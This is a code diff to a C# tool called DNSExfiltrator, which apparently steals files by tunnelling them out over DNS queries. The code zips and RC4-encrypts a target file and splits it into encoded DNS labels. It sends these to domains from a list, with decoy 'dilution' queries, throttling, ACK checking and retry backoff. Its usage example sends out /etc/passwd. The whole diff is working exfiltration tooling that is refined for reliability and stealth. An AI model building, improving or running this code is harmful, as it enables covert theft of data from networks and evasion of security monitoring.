@@ -22,28 +22,25 @@ namespace DNSExfiltrator
     public class DNSExfiltrator
     {
         private static string[] map = new string[] { "kit", "van", "web", "you", "for", "set", "big", "fin", "sly", "app", "get", "hot", "mix", "dug", "ace", "arm", "era", "red", "led", "not", "hut", "car", "pen", "man", "she", "all", "sin", "leo", "sir", "run", "cut", "chi" };
-        private static string[] chunkIndexEnc = new string[] { "fox", "dog", "cat", "bat", "owl", "ant", "bee", "fly", "cow", "pig", "rat", "hen", "ram", "eel", "elk", "jay", "cod", "doe", "ewe", "pup", "cub", "pod", "bud", "oak", "elm", "ash", "fir", "ivy", "ore", "gem", "tin", "ion", "gas", "oil", "ice", "mud", "fog", "dew", "sun", "sky", "sea", "bay", "dam", "pit", "rod", "axe", "bow", "net", "oar", "urn" };
-        private static string[] seqModes = new string[] { "PLAIN", "LCR", "ENC" };
 
         public DNSExfiltrator() { }
 
         private static void PrintUsage()
         {
-            Console.WriteLine("Usage: mono DNSExfiltrator.exe <file> <domain> <password> [options]");
+            Console.WriteLine("Usage: mono DNSExfiltrator.exe <file> <domain file> <password> [options]");
             Console.WriteLine("");
             Console.WriteLine("Options:");
             Console.WriteLine("  s=<server>    DNS server IP address");
             Console.WriteLine("  t=<ms>        Throttle time in milliseconds");
             Console.WriteLine("  tr=<ms>       Random throttle (0 to ms)");
             Console.WriteLine("  l=<size>      Max label length (default: 63)");
-            Console.WriteLine("  e=<encoding>  Encoding: base32map, base32, base64, hex (default: base32map)");
+            Console.WriteLine("  e=<encoding>  Encoding: base32map, base32, hex (default: base32map)");
             Console.WriteLine("  retry=<n>     Max retry attempts (default: 3)");
             Console.WriteLine("  retrydelay=<ms>  Delay before retry (default: 1000)");
-            Console.WriteLine("  dil=<count>  Number of dilution requests sent between two tunneling reqeusts (default: 0)");
-            Console.WriteLine("  seq=['PLAIN', 'LCR', 'ENC']  Sequence number mode");
+            Console.WriteLine("  dil=<count>  Number of dilution requests sent between two tunneling requests (default: 0)");
             Console.WriteLine("");
             Console.WriteLine("Example:");
-            Console.WriteLine("  mono DNSExfiltrator.exe /etc/passwd test.com pass123 s=127.0.0.1 e=base64 l=20");
+            Console.WriteLine("  mono DNSExfiltrator.exe /etc/passwd domains.txt pass123 s=127.0.0.1 e=base32 l=20");
         }
 
         private static void PrintColor(string text)
@@ -68,12 +65,7 @@ namespace DNSExfiltrator
             return Base32.ToBase32String(data).Replace("=", "");
         }
 
-        private static string ToBase64(byte[] data)
-        {
-            return Convert.ToBase64String(data).Replace("=", "").Replace("+", "-").Replace("/", "_");
-        }
-
-        private static string ToHex(byte[] data)
+private static string ToHex(byte[] data)
         {
             return BitConverter.ToString(data).Replace("-", "").ToLower();
         }
@@ -97,7 +89,6 @@ namespace DNSExfiltrator
         private static string Encode(byte[] data, string encoding)
         {
             if (encoding == "base32") return ToBase32(data);
-            if (encoding == "base64") return ToBase64(data);
             if (encoding == "hex") return ToHex(data);
             return ToBase32Map(data);
         }
@@ -106,18 +97,16 @@ namespace DNSExfiltrator
         {
             if (encoding == "base32map") return 0;
             if (encoding == "base32") return 1;
-            if (encoding == "base64") return 2;
-            if (encoding == "hex") return 3;
+            if (encoding == "hex") return 2;
             return 0;
         }
 
         private static string buildDilutionDomain(Random rnd)
         {
-            char[] vowels = new char[] { 'a', 'e', 'i', 'o', 'u', 'w'};
+            char[] vowels = new char[] { 'a', 'e', 'i', 'o', 'u', 'w' };
             char baseChar = vowels[rnd.Next(vowels.Length)];
-            int length = rnd.Next(1,3);
-            string subdomain = new string(baseChar, length);
-            return subdomain;
+            int length = rnd.Next(3, 6);  // Generate 3-5 char subdomains (avoid 1-char)
+            return new string(baseChar, length);
         }
 
         private static bool VerifyAck(string reply, int expectedValue)
@@ -138,6 +127,71 @@ namespace DNSExfiltrator
             }
         }
 
+        public static class RetryHelper
+        {
+            public enum FailureType
+            {
+                None,
+                DnsError,
+                EmptyReply,
+                WrongAck,
+                Timeout
+            }
+            
+            public static int CalculateBackoffDelay(int baseDelay, int attempt, int maxDelay = 10000)
+            {
+                // Exponential backoff: baseDelay * 2^attempt
+                // Cap at maxDelay (10 seconds)
+                int delay = baseDelay * (int)Math.Pow(2, attempt);
+                return Math.Min(delay, maxDelay);
+            }
+            
+            public static FailureType ClassifyFailure(Exception ex, string reply, int expectedSeq)
+            {
+                if (ex != null)
+                {
+                    if (ex is System.Net.Sockets.SocketException || ex is System.Net.WebException)
+                        return FailureType.DnsError;
+                    return FailureType.DnsError;
+                }
+                if (string.IsNullOrEmpty(reply))
+                    return FailureType.EmptyReply;
+                
+                // Check if it's a wrong ACK
+                if (!string.IsNullOrEmpty(reply))
+                {
+                    try
+                    {
+                        string[] octets = reply.Split('.');
+                        if (octets.Length == 4)
+                        {
+                            int lastOctet = int.Parse(octets[3]);
+                            if (lastOctet != expectedSeq)
+                                return FailureType.WrongAck;
+                        }
+                    }
+                    catch { }
+                }
+                
+                return FailureType.Timeout;
+            }
+            
+            public static void LogRetry(int attempt, int maxAttempts, FailureType failureType, int delayMs)
+            {
+                string failureDesc = "";
+                switch (failureType)
+                {
+                    case FailureType.DnsError: failureDesc = "DNS error"; break;
+                    case FailureType.EmptyReply: failureDesc = "Empty reply"; break;
+                    case FailureType.WrongAck: failureDesc = "Wrong ACK"; break;
+                    case FailureType.Timeout: failureDesc = "Timeout"; break;
+                }
+                Console.Write("\r[!] " + failureDesc + ", retrying... (" + (attempt + 1) + "/" + maxAttempts + ")    ");
+                if (delayMs > 0)
+                    Thread.Sleep(delayMs);
+            }
+        }
+
         public static void Main(string[] args)
         {
             string filePath = String.Empty;
@@ -151,7 +205,6 @@ namespace DNSExfiltrator
             int maxRetries = 3;
             int retryDelay = 1000;
             int dilRate = 0;
-            string seqMode = "PLAIN";
 
             if (args.Length < 3)
             {
@@ -170,15 +223,52 @@ namespace DNSExfiltrator
                 int i = 3;
                 while (i < args.Length)
                 {
-                    if (args[i].StartsWith("s=")) dnsServer = args[i].Split('=')[1];
-                    else if (args[i].StartsWith("t=")) throttleTime = Convert.ToInt32(args[i].Split('=')[1]);
-                    else if (args[i].StartsWith("tr=")) throttleRandomTime = Convert.ToInt32(args[i].Split('=')[1]);
-                    else if (args[i].StartsWith("l=")) labelMaxSize = Convert.ToInt32(args[i].Split('=')[1]);
-                    else if (args[i].StartsWith("e=")) encoding = args[i].Split('=')[1];
-                    else if (args[i].StartsWith("retry=")) maxRetries = Convert.ToInt32(args[i].Split('=')[1]);
-                    else if (args[i].StartsWith("retrydelay=")) retryDelay = Convert.ToInt32(args[i].Split('=')[1]);
-                    else if (args[i].StartsWith("dil=")) dilRate = Convert.ToInt32(args[i].Split('=')[1]);
-                    else if (args[i].StartsWith("seq=")) seqMode = (args[i].Split('=')[1]).ToUpper();
+                    string arg = args[i];
+                    try
+                    {
+                        if (arg.StartsWith("s=")) dnsServer = arg.Split('=')[1];
+                        else if (arg.StartsWith("t="))
+                        {
+                            throttleTime = Convert.ToInt32(arg.Split('=')[1]);
+                            if (throttleTime < 0) throw new ArgumentException("Throttle time cannot be negative");
+                        }
+                        else if (arg.StartsWith("tr="))
+                        {
+                            throttleRandomTime = Convert.ToInt32(arg.Split('=')[1]);
+                            if (throttleRandomTime < 0) throw new ArgumentException("Random throttle time cannot be negative");
+                        }
+                        else if (arg.StartsWith("l="))
+                        {
+                            labelMaxSize = Convert.ToInt32(arg.Split('=')[1]);
+                            if (labelMaxSize < 1 || labelMaxSize > 63) throw new ArgumentException("Label max size must be 1-63");
+                        }
+                        else if (arg.StartsWith("e="))
+                        {
+                            encoding = arg.Split('=')[1];
+                            if (encoding != "base32" && encoding != "base32map" && encoding != "hex")
+                                throw new ArgumentException("Encoding must be base32, base32map or hex");
+                        }
+                        else if (arg.StartsWith("retry="))
+                        {
+                            maxRetries = Convert.ToInt32(arg.Split('=')[1]);
+                            if (maxRetries < 0) throw new ArgumentException("Retry count cannot be negative");
+                        }
+                        else if (arg.StartsWith("retrydelay="))
+                        {
+                            retryDelay = Convert.ToInt32(arg.Split('=')[1]);
+                            if (retryDelay < 0) throw new ArgumentException("Retry delay cannot be negative");
+                        }
+                        else if (arg.StartsWith("dil="))
+                        {
+                            dilRate = Convert.ToInt32(arg.Split('=')[1]);
+                            if (dilRate < 0) throw new ArgumentException("Dilution rate cannot be negative");
+                        }
+                    }
+                    catch (Exception e)
+                    {
+                        PrintColor("[!] Invalid argument: " + arg + " - " + e.Message);
+                        return;
+                    }
                     i++;
                 }
             }
@@ -192,12 +282,6 @@ namespace DNSExfiltrator
             if (!File.Exists(domainFile))
             {
                 PrintColor("[!] Domain List not found: " + domainFile);
-                return;
-            }
-
-            if (!seqModes.Contains(seqMode))
-            {
-                PrintColor("[!] Sequence Mode unknown: " + seqMode);
                 return;
             }
 
@@ -217,7 +301,6 @@ namespace DNSExfiltrator
             PrintColor("[*] Max label size: " + labelMaxSize);
             PrintColor("[*] Max retries: " + maxRetries);
             PrintColor("[*] Retry delay: " + retryDelay + "ms");
-            PrintColor("[*] Seq Mode: " + seqMode);
             PrintColor("[*] Dilution Queries per Request: " + dilRate);
 
             // ZIP file
@@ -238,30 +321,50 @@ namespace DNSExfiltrator
 
             PrintColor(String.Format("[*] File size: {0} bytes", zipData.Length));
 
-            // Encrypt
-            RC4 rc4 = new RC4(Encoding.UTF8.GetBytes(password));
-            byte[] encrypted = rc4.Encrypt(zipData, zipData.Length);
-
-            Random rnd = new Random();
-
-            // Encode all data first
-            string allEncodedData = Encode(encrypted, encoding).ToLower();
-            PrintColor(String.Format("[*] Encoded data length: {0} chars", allEncodedData.Length));
-
-            // Calculate effective label size for base32map (must be multiple of 3)
+            // Calculate effective label size for base32map (number of base32 chars before mapping)
             int effectiveLabelSize = labelMaxSize;
             if (encoding == "base32map")
             {
-                effectiveLabelSize = (labelMaxSize / 3) * 3;  // Round down to multiple of 3
-                PrintColor(String.Format("[*] Effective label size (base32map): {0} chars", effectiveLabelSize));
+                effectiveLabelSize = labelMaxSize / 3;  // Number of base32 characters (each maps to 3 chars)
+                PrintColor(String.Format("[*] Effective label size (base32map): {0} base32 chars", effectiveLabelSize));
             }
 
-            // Calculate total requests
-            int totalRequests = (int)Math.Ceiling((double)allEncodedData.Length / effectiveLabelSize);
-            PrintColor(String.Format("[*] Total requests needed: {0}", totalRequests));
+            // Calculate chunk size in bytes based on encoding (account for encoding overhead).
+            // One byte per chunk stays reserved: the sequence number used to travel inside
+            // the chunk (FIX for B2-ENC-001) and now has its own label; keeping the byte
+            // keeps chunk sizes comparable with earlier runs.
+            int chunkSize;
+            int overheadBytes = 1;
 
-            // INIT with totalRequests (not chunks!)
-            string initPayload = EncodingToNumber(encoding) + "|" + totalRequests;
+            switch (encoding)
+            {
+                case "hex":
+                    // hex: n bytes -> n * 2 chars
+                    chunkSize = effectiveLabelSize / 2 - overheadBytes;
+                    break;
+                case "base32map":
+                case "base32":
+                    // base32: n bytes -> ceil(n * 8/5) chars. For base32map,
+                    // effectiveLabelSize already counts base32 characters (labelMaxSize / 3),
+                    // each of which becomes a three-letter word.
+                    chunkSize = (effectiveLabelSize * 5) / 8 - overheadBytes;
+                    break;
+                default:
+                    PrintColor("[!] Unsupported encoding: " + encoding);
+                    return;
+            }
+
+            if (chunkSize < 1)
+            {
+                PrintColor(String.Format("[!] Label size {0} is too small for {1}: no room for data", labelMaxSize, encoding));
+                return;
+            }
+            PrintColor(String.Format("[*] Chunk size: {0} bytes per query", chunkSize));
+
+            // INIT: "<encoding>|<file size>|". The trailing '|' marks the end: the
+            // server decodes the init after every part, and without it a prefix such
+            // as "1|303" of "1|3030" would already look complete.
+            string initPayload = EncodingToNumber(encoding) + "|" + zipData.Length + "|";
             string initEnc = ToBase32Map(Encoding.UTF8.GetBytes(initPayload)).ToLower();
 
             PrintColor("[*] Init payload: " + initPayload);
@@ -271,25 +374,29 @@ namespace DNSExfiltrator
             PrintColor(String.Format("[*] Sending init in {0} request(s)...", initChunks));
 
             // Send init with retry
+            Random rnd = new Random();
             for (int i = 0; i < initChunks; i++)
             {
                 int len = Math.Min(labelMaxSize, initEnc.Length - (i * labelMaxSize));
                 string initPart = initEnc.Substring(i * labelMaxSize, len);
-                string request = initPart + "." + domainList[i];
+                string request = initPart + "." + domainList[i % domainList.Length];
 
                 bool success = false;
+                RetryHelper.FailureType lastFailure = RetryHelper.FailureType.None;
+                
                 for (int attempt = 0; attempt < maxRetries && !success; attempt++)
                 {
                     if (attempt > 0)
                     {
-                        PrintColor(String.Format("[*] Retry {0}/{1} for init part {2}", attempt, maxRetries, i + 1));
-                        Thread.Sleep(retryDelay);
+                        // FIX for B4-RETRY-002: Exponential backoff
+                        int backoffDelay = RetryHelper.CalculateBackoffDelay(retryDelay, attempt);
+                        RetryHelper.LogRetry(attempt, maxRetries, lastFailure, backoffDelay);
                     }
 
                     try
                     {
-                        string reply = String.IsNullOrEmpty(dnsServer) ? 
-                            DNSResolver.GetARecord(request) : 
+                        string reply = String.IsNullOrEmpty(dnsServer) ?
+                            DNSResolver.GetARecord(request) :
                             DGResolver.GetARecord(dnsServer, request);
 
                         if (!String.IsNullOrEmpty(reply))
@@ -297,16 +404,24 @@ namespace DNSExfiltrator
                             PrintColor("[+] Init part " + (i + 1) + " OK (Reply: " + reply + ")");
                             success = true;
                         }
+                        else
+                        {
+                            // FIX for B4-RETRY-001: Track failure type
+                            lastFailure = RetryHelper.FailureType.EmptyReply;
+                        }
                     }
                     catch (Exception e)
                     {
-                        PrintColor("[!] Init part " + (i + 1) + " failed: " + e.Message);
+                        // FIX for B4-RETRY-001: Track failure type
+                        lastFailure = RetryHelper.FailureType.DnsError;
+                        if (attempt == 0)
+                            PrintColor("[!] Init part " + (i + 1) + " failed: " + e.Message);
                     }
                 }
 
                 if (!success)
                 {
-                    PrintColor("[!] Init failed after " + maxRetries + " attempts");
+                    PrintColor("[!] Init failed after " + maxRetries + " attempts (last failure: " + lastFailure + ")");
                     return;
                 }
 
@@ -315,95 +430,100 @@ namespace DNSExfiltrator
 
             PrintColor("[+] Init complete!");
 
-            long mod = (long)Math.Pow(2,31) - 1;
-            LCG sequenceNumberGen = new LCG(mod, 16807, 0, (long)totalRequests);
+            // Create RC4 instance for streaming encryption (maintains state)
+            RC4 rc4 = new RC4(Encoding.UTF8.GetBytes(password));
+
 
             // Send data with ACK verification
             int requestsSent = 0;
-            int seq_number = 0;
-            for (int offset = 0; offset < allEncodedData.Length; offset += effectiveLabelSize)
+            int totalBytesSent = 0;
+
+            for (int offset = 0; offset < zipData.Length; offset += chunkSize)
             {
                 if (dilRate > 0 && requestsSent != 0)
                 {
                     for (int i = 0; i < dilRate; i++)
                     {
                         string dil_request = buildDilutionDomain(rnd) + "." + domainList[(requestsSent + initChunks) % domainList.Length];
-                        string dil_reply = String.IsNullOrEmpty(dnsServer) ? 
-                            DNSResolver.GetARecord(dil_request) : 
+                        string dil_reply = String.IsNullOrEmpty(dnsServer) ?
+                            DNSResolver.GetARecord(dil_request) :
                             DGResolver.GetARecord(dnsServer, dil_request);
 
                         if (!String.IsNullOrEmpty(dil_reply))
                         {
                             PrintColor("[+] Dilution sent");
                         }
-                       //Throttle(throttleTime, throttleRandomTime, rnd);
                     }
                 }
-                int len = Math.Min(effectiveLabelSize, allEncodedData.Length - offset);
-                string dataPart = allEncodedData.Substring(offset, len);
-                if (seqMode == "ENC") 
+
+                int len = Math.Min(chunkSize, zipData.Length - offset);
+                byte[] chunk = new byte[len]; // No sequence byte - sent in label only
+                Array.Copy(zipData, offset, chunk, 0, len);
+
+                // Encrypt this chunk (no seq byte - seq is in label)
+                byte[] encryptedChunk = rc4.Encrypt(chunk, chunk.Length);
+
+                // Encode
+                string encodedChunk = Encode(encryptedChunk, encoding).ToLower();
+
+                // FIX for B3-CHK-001: Enforce label length limit
+                if (encodedChunk.Length > labelMaxSize)
                 {
-                    seq_number = (int)sequenceNumberGen.Next() % chunkIndexEnc.Length;
+                    PrintColor(String.Format("[!] ERROR: Encoded chunk exceeds labelMaxSize! ({0} > {1})", encodedChunk.Length, labelMaxSize));
+                    continue;
                 }
-                else if (seqMode == "LCR")
-                {
-                    seq_number = (int)sequenceNumberGen.Next() % 256;
-                }
-                else
-                {
-                    seq_number = requestsSent % 256;
-                }
-                string seqSegment = "";
-                if (seqMode == "PLAIN" || seqMode == "LCR") {
-                    seqSegment =(seq_number).ToString();
-                }
-                else if (seqMode == "ENC") {
-                    seqSegment = chunkIndexEnc[seq_number];
-                }
-                
-                string request = seqSegment + "." + dataPart + "." + domainList[(requestsSent + initChunks) % domainList.Length];
+
+                // Send as multi-label: seq.encodedData.domain.com
+                // Use requestsSent % 256 to match the encrypted sequence byte
+                string request = (requestsSent % 256) + "." + encodedChunk + "." + domainList[(requestsSent + initChunks) % domainList.Length];
 
                 bool success = false;
+                RetryHelper.FailureType lastFailure = RetryHelper.FailureType.None;
+                
                 for (int attempt = 0; attempt < maxRetries && !success; attempt++)
                 {
                     if (attempt > 0)
                     {
-                        Thread.Sleep(retryDelay);
+                        // FIX for B4-RETRY-002: Exponential backoff
+                        int backoffDelay = RetryHelper.CalculateBackoffDelay(retryDelay, attempt);
+                        RetryHelper.LogRetry(attempt, maxRetries, lastFailure, backoffDelay);
                     }
 
                     try
                     {
-                        string reply = String.IsNullOrEmpty(dnsServer) ? 
-                            DNSResolver.GetARecord(request) : 
+                        string reply = String.IsNullOrEmpty(dnsServer) ?
+                            DNSResolver.GetARecord(request) :
                             DGResolver.GetARecord(dnsServer, request);
 
-                        if (VerifyAck(reply, seq_number))
+                        if (String.IsNullOrEmpty(reply))
+                        {
+                            // FIX for B4-RETRY-001: Track failure type
+                            lastFailure = RetryHelper.FailureType.EmptyReply;
+                        }
+                        else if (VerifyAck(reply, requestsSent % 256))
                         {
                             success = true;
                             requestsSent++;
-                            Console.Write("[+] Progress: {0}/{1}    \n", requestsSent, totalRequests);
+                            totalBytesSent += len;
+                            Console.Write("[+] Progress: {0} bytes    \n", totalBytesSent);
                         }
                         else
                         {
-                            if (attempt < maxRetries - 1)
-                            {
-                                Console.Write("\r[!] Wrong ACK, retrying... ({0}/{1})    ", attempt + 1, maxRetries);
-                            }
+                            // FIX for B4-RETRY-001: Track failure type
+                            lastFailure = RetryHelper.FailureType.WrongAck;
                         }
                     }
                     catch
                     {
-                        if (attempt < maxRetries - 1)
-                        {
-                            Console.Write("\r[!] Request failed, retrying... ({0}/{1})    ", attempt + 1, maxRetries);
-                        }
+                        // FIX for B4-RETRY-001: Track failure type
+                        lastFailure = RetryHelper.FailureType.DnsError;
                     }
                 }
 
                 if (!success)
                 {
                     Console.WriteLine();
-                    PrintColor(String.Format("[!] Failed to send request {0} after {1} attempts", requestsSent, maxRetries));
+                    PrintColor(String.Format("[!] Failed to send request {0} after {1} attempts (last failure: {2})", requestsSent, maxRetries, lastFailure));
                     return;
                 }
 
@@ -413,124 +533,104 @@ namespace DNSExfiltrator
             Console.WriteLine();
             PrintColor("[+] Done!");
         }
-    }
 
-    public class RC4
-    {
-        private byte[] S = new byte[256];
-
-        public RC4(byte[] key)
+        public class RC4
         {
-            for (int i = 0; i < 256; i++) S[i] = (byte)i;
-            int j = 0;
-            for (int i = 0; i < 256; i++)
+            private byte[] S = new byte[256];
+            private int x = 0;
+            private int y = 0;
+
+            public RC4(byte[] key)
             {
-                j = (j + S[i] + key[i % key.Length]) & 0xFF;
-                byte temp = S[i]; S[i] = S[j]; S[j] = temp;
-            }
-        }
-
-        public byte[] Encrypt(byte[] data, int size)
-        {
-            byte[] result = new byte[size];
-            Array.Copy(data, result, size);
-            int x = 0, y = 0;
-            for (int i = 0; i < size; i++)
-            {
-                x = (x + 1) & 0xFF;
-                y = (y + S[x]) & 0xFF;
-                byte temp = S[x]; S[x] = S[y]; S[y] = temp;
-                result[i] ^= S[(S[x] + S[y]) & 0xFF];
-            }
-            return result;
-        }
-    }
-
-    public static class Base32
-    {
-        private static string base32Alphabet = "ABCDEFGHIJKLMNOPQRSTUVWXYZ234567";
-
-        public static string ToBase32String(byte[] data)
-        {
-            StringBuilder result = new StringBuilder();
-            int buffer = data[0];
-            int next = 1;
-            int bitsLeft = 8;
-
-            while (bitsLeft > 0 || next < data.Length)
-            {
-                if (bitsLeft < 5)
+                for (int i = 0; i < 256; i++) S[i] = (byte)i;
+                int j = 0;
+                for (int i = 0; i < 256; i++)
                 {
-                    if (next < data.Length)
-                    {
-                        buffer <<= 8;
-                        buffer |= data[next++];
-                        bitsLeft += 8;
-                    }
-                    else
-                    {
-                        int pad = 5 - bitsLeft;
-                        buffer <<= pad;
-                        bitsLeft += pad;
-                    }
+                    j = (j + S[i] + key[i % key.Length]) & 0xFF;
+                    byte temp = S[i]; S[i] = S[j]; S[j] = temp;
                 }
-                int index = (buffer >> (bitsLeft - 5)) & 0x1F;
-                bitsLeft -= 5;
-                result.Append(base32Alphabet[index]);
             }
-            return result.ToString();
+
+            public byte[] Encrypt(byte[] data, int size)
+            {
+                byte[] result = new byte[size];
+                Array.Copy(data, result, size);
+                for (int i = 0; i < size; i++)
+                {
+                    x = (x + 1) & 0xFF;
+                    y = (y + S[x]) & 0xFF;
+                    byte temp = S[x]; S[x] = S[y]; S[y] = temp;
+                    result[i] ^= S[(S[x] + S[y]) & 0xFF];
+                }
+                return result;
+            }
         }
 
-        public static int CharToInt(char c)
+        public static class Base32
         {
-            return base32Alphabet.IndexOf(char.ToUpper(c));
-        }
-    }
+            private static string base32Alphabet = "ABCDEFGHIJKLMNOPQRSTUVWXYZ234567";
 
-    public static class DNSResolver
-    {
-        public static string GetARecord(string domain)
+            public static string ToBase32String(byte[] data)
+            {
+                StringBuilder result = new StringBuilder();
+                int buffer = data[0];
+                int next = 1;
+                int bitsLeft = 8;
+
+                while (bitsLeft > 0 || next < data.Length)
+                {
+                    if (bitsLeft < 5)
+                    {
+                        if (next < data.Length)
+                        {
+                            buffer <<= 8;
+                            buffer |= data[next++];
+                            bitsLeft += 8;
+                        }
+                        else
+                        {
+                            int pad = 5 - bitsLeft;
+                            buffer <<= pad;
+                            bitsLeft += pad;
+                        }
+                    }
+                    int index = (buffer >> (bitsLeft - 5)) & 0x1F;
+                    bitsLeft -= 5;
+                    result.Append(base32Alphabet[index]);
+                }
+                return result.ToString();
+            }
+
+            public static int CharToInt(char c)
+            {
+                return base32Alphabet.IndexOf(char.ToUpper(c));
+            }
+        }
+
+        public static class DNSResolver
         {
-            IPHostEntry hostEntry = Dns.GetHostEntry(domain);
-            return hostEntry.AddressList.Length > 0 ? hostEntry.AddressList[0].ToString() : "";
+            public static string GetARecord(string domain)
+            {
+                IPHostEntry hostEntry = Dns.GetHostEntry(domain);
+                return hostEntry.AddressList.Length > 0 ? hostEntry.AddressList[0].ToString() : "";
+            }
         }
-    }
 
-    public static class DGResolver
-    {
-        public static string GetARecord(string dnsServer, string domain)
+        public static class DGResolver
         {
-            ProcessStartInfo psi = new ProcessStartInfo();
-            psi.FileName = "dig";
-            psi.Arguments = String.Format("@{0} {1} +short", dnsServer, domain);
-            psi.RedirectStandardOutput = true;
-            psi.UseShellExecute = false;
-            psi.CreateNoWindow = true;
-            Process proc = Process.Start(psi);
-            string output = proc.StandardOutput.ReadToEnd();
-            proc.WaitForExit();
-            return output.Trim();
+            public static string GetARecord(string dnsServer, string domain)
+            {
+                ProcessStartInfo psi = new ProcessStartInfo();
+                psi.FileName = "dig";
+                psi.Arguments = String.Format("@{0} {1} +short", dnsServer, domain);
+                psi.RedirectStandardOutput = true;
+                psi.UseShellExecute = false;
+                psi.CreateNoWindow = true;
+                Process proc = Process.Start(psi);
+                string output = proc.StandardOutput.ReadToEnd();
+                proc.WaitForExit();
+                return output.Trim();
+            }
         }
-    }
-
-    public class LCG
-    {
-        static long _mod;
-        static long _a;
-        static long _c;
-        long value;
-
-        public LCG(long mod, long a, long c, long seed) {
-            _mod = mod;
-            _a = a;
-            _c = c;
-            value = seed;
-        }
-
-        public long Next() {
-            value = (_a * value + _c) % _mod;
-            return value;
-        }
-
     }
 }
